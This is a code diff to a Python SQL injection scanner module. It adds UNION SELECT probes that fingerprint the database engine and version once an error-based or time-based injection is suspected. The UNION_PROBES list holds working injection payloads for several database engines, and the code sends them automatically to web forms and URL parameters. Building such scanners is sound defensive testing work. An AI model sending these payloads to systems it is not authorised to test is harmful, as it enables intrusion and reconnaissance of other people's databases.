@@ -4,13 +4,58 @@ sql_injection.py — SQL Injection scanner (OWASP A03:2021 Injection).
 Tests for error-based and time-based blind SQL injection in:
 - HTML form fields (POST and GET)
 - URL query parameters
+
+Phase 12 (§M.6): after an error-based or time-based candidate the module sends the
+bounded UNION SELECT DB-metadata probes and records ONLY the DB engine + version
+string (``db_version`` + ``proof = "union_select_metadata"``) — no schema, no table
+and no user data. The finding stays ``suspected``; the verification pipeline decides
+promotion.
 """
+import re
 import time
-from typing import List
+from typing import List, Optional, Tuple
 from urllib.parse import urlparse, parse_qs
 
 import requests
 from .scanner_base import ScannerBase, fill_form, injectable_inputs
+
+#: UNION SELECT DB-metadata probes (Phase 12 §M.6) — proof-of-exploitability via the
+#: DB engine + version string ONLY: no schema dump, no table dump, no user data.
+UNION_PROBES = (
+    "' UNION SELECT 1,version(),3-- ",
+    "' UNION SELECT 1,@@version,3-- ",
+    "' UNION SELECT 1,banner,3 FROM v$version-- ",
+    "' UNION SELECT 1,sqlite_version(),3-- ",
+    "' UNION SELECT 1,version(),3,4-- ",
+)
+
+#: Frozen DB version markers: ``(engine, compiled pattern)``; group 1 is the version.
+#: Each pattern needs the engine name next to the version (``MySQL 8.0.35`` or the
+#: MariaDB banner form ``10.6.12-MariaDB``), so a version elsewhere in the page
+#: can never be attributed to an engine.
+DB_VERSION_PATTERNS = (
+    ("MySQL/MariaDB", re.compile(r"(?i)(\d+\.\d+\.\d+)[-\s]{0,2}\b(?:MySQL|MariaDB)\b")),
+    ("MySQL/MariaDB", re.compile(r"(?i)\b(?:MySQL|MariaDB)\b[\s/:-]{1,3}(\d+\.\d+\.\d+)")),
+    ("PostgreSQL", re.compile(r"(?i)\bPostgreSQL\b[\s:]{1,2}(\d+(?:\.\d+)+)")),
+    ("MSSQL", re.compile(r"(?i)\bMicrosoft SQL Server\b[\s:]{0,2}(\d+(?:\.\d+)*)")),
+    ("Oracle", re.compile(r"(?i)\bOracle\b[^\n]{0,60}?(\d+(?:\.\d+)+)")),
+    ("SQLite", re.compile(r"(?i)\bSQLite\b[^\n]{0,20}?(\d+\.\d+\.\d+)")),
+)
+
+
+def match_db_version(body: str) -> Optional[Tuple[str, str]]:
+    """The first frozen ``(engine, version)`` metadata pair in *body*, or ``None``.
+
+    A match needs the engine name **and** a version string next to it, so a
+    reflected UNION payload (which carries neither) can never match.
+    """
+    if not body:
+        return None
+    for engine, pattern in DB_VERSION_PATTERNS:
+        match = pattern.search(body)
+        if match:
+            return engine, match.group(1)
+    return None
 
 
 class SQLiScanner(ScannerBase):
@@ -172,9 +217,37 @@ class SQLiScanner(ScannerBase):
                 if (again - base_elapsed < self.TIME_THRESHOLD or control_timeout
                         or control - base_elapsed >= self.TIME_THRESHOLD):
                     continue
-                return [self._time_finding(kind, url, param, payload, elapsed,
-                                           base_elapsed, timed_out)]
+                finding = self._time_finding(kind, url, param, payload, elapsed,
+                                             base_elapsed, timed_out)
+                self._apply_union_proof(finding, send_for)
+                return [finding]
         return []
+
+    def _apply_union_proof(self, finding: dict, send_for) -> dict:
+        """Enrich a candidate SQLi finding with the UNION SELECT DB-metadata proof (§M.6).
+
+        Bounded to the DB engine + version string: no schema is listed, no table is
+        dumped and no user data is read. The finding stays ``suspected`` — the existing
+        verification pipeline decides promotion. ``send_for(value)`` performs one
+        request for a probe against the same parameter/form.
+        """
+        for payload in UNION_PROBES:
+            try:
+                resp = send_for(payload)
+            except requests.RequestException:
+                continue
+            self._pause()
+            if resp is None or int(getattr(resp, "status_code", 500) or 500) >= 400:
+                continue
+            matched = match_db_version(getattr(resp, "text", "") or "")
+            if matched is None:
+                continue
+            engine, version = matched
+            finding["db_version"] = {"engine": engine, "version": version}
+            finding["proof"] = "union_select_metadata"
+            self.attach_response_context(finding, resp)
+            return finding
+        return finding
 
     def _test_form_post(self, form: dict) -> List[dict]:
         """Test a POST form for SQLi."""
@@ -184,6 +257,11 @@ class SQLiScanner(ScannerBase):
         if not targets:
             return results
         param_names = ", ".join(i["name"] for i in targets)
+        action = form["action"]
+
+        def send_for(value: str) -> requests.Response:
+            return self.session.post(action, data=fill_form(inputs, value),
+                                     timeout=self.TIME_THRESHOLD + 3, allow_redirects=True)
 
         for payload in self._error_payloads[: self.MAX_PAYLOADS]:
             data = fill_form(inputs, payload)
@@ -216,13 +294,10 @@ class SQLiScanner(ScannerBase):
                         payload=payload,
                     ))
                     self.attach_response_context(results[-1], resp, payload)
+                    self._apply_union_proof(results[-1], send_for)
                     return results  # One finding per form is enough
 
-        action = form["action"]
-        return self._time_scan(
-            action, param_names, "form",
-            lambda v: self.session.post(action, data=fill_form(inputs, v),
-                                        timeout=self.TIME_THRESHOLD + 3, allow_redirects=True))
+        return self._time_scan(action, param_names, "form", send_for)
 
     def _test_form_get(self, form: dict) -> List[dict]:
         """Test a GET form by appending params to URL."""
@@ -232,6 +307,11 @@ class SQLiScanner(ScannerBase):
         if not targets:
             return results
         param_names = ", ".join(i["name"] for i in targets)
+        action = form["action"]
+
+        def send_for(value: str) -> requests.Response:
+            return self.session.get(action, params=fill_form(inputs, value),
+                                    timeout=self.TIME_THRESHOLD + 3)
 
         for payload in self._error_payloads[: self.MAX_PAYLOADS]:
             params = fill_form(inputs, payload)
@@ -255,14 +335,11 @@ class SQLiScanner(ScannerBase):
                             parameter=param_names,
                             payload=payload,
                         ), resp, payload))
+                        self._apply_union_proof(results[-1], send_for)
                         return results
             except requests.RequestException:
                 continue
-        action = form["action"]
-        return self._time_scan(
-            action, param_names, "form",
-            lambda v: self.session.get(action, params=fill_form(inputs, v),
-                                       timeout=self.TIME_THRESHOLD + 3))
+        return self._time_scan(action, param_names, "form", send_for)
 
     def _test_url_param(self, param_info: dict) -> List[dict]:
         """Test a URL parameter for SQLi."""
@@ -271,6 +348,12 @@ class SQLiScanner(ScannerBase):
         param = param_info["param_name"]
         parsed = urlparse(url)
         params = parse_qs(parsed.query, keep_blank_values=True)
+        base = f"{parsed.scheme}://{parsed.netloc}{parsed.path}"
+
+        def send(value):
+            q = {k: v[0] for k, v in params.items()}
+            q[param] = value
+            return self.session.get(base, params=q, timeout=self.TIME_THRESHOLD + 3)
 
         for payload in self._error_payloads[: self.MAX_PAYLOADS]:
             test_params = dict(params)
@@ -296,14 +379,8 @@ class SQLiScanner(ScannerBase):
                             parameter=param,
                             payload=payload,
                         ), resp, payload))
+                        self._apply_union_proof(results[-1], send)
                         return results
             except requests.RequestException:
                 continue
-        base = f"{parsed.scheme}://{parsed.netloc}{parsed.path}"
-
-        def send(value):
-            q = {k: v[0] for k, v in params.items()}
-            q[param] = value
-            return self.session.get(base, params=q, timeout=self.TIME_THRESHOLD + 3)
-
         return self._time_scan(url, param, "param", send)
